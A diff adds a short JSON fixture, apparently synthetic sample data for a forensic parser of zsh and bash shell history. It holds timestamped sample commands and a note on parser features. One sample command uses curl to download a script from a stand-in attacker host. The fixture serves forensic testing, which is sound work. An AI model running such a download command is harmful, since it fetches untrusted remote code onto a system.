@@ -1,0 +1,7 @@
+{
+  "sample": "Synthetic Linux zsh extended history plus bash HISTTIMEFORMAT history",
+  "status": "validated",
+  "zsh_command": "curl http://evil.example/x.sh at 2023-11-14T22:13:20Z",
+  "bash_command": "veracrypt secret.vc at 2023-11-14T22:15:00Z",
+  "manual_handoff": "Shell history rows now preserve original line numbers, decoded commands, epoch-derived UTC timestamps where shells recorded them, interesting flags and explicit caveats about untimed history formats."
+}
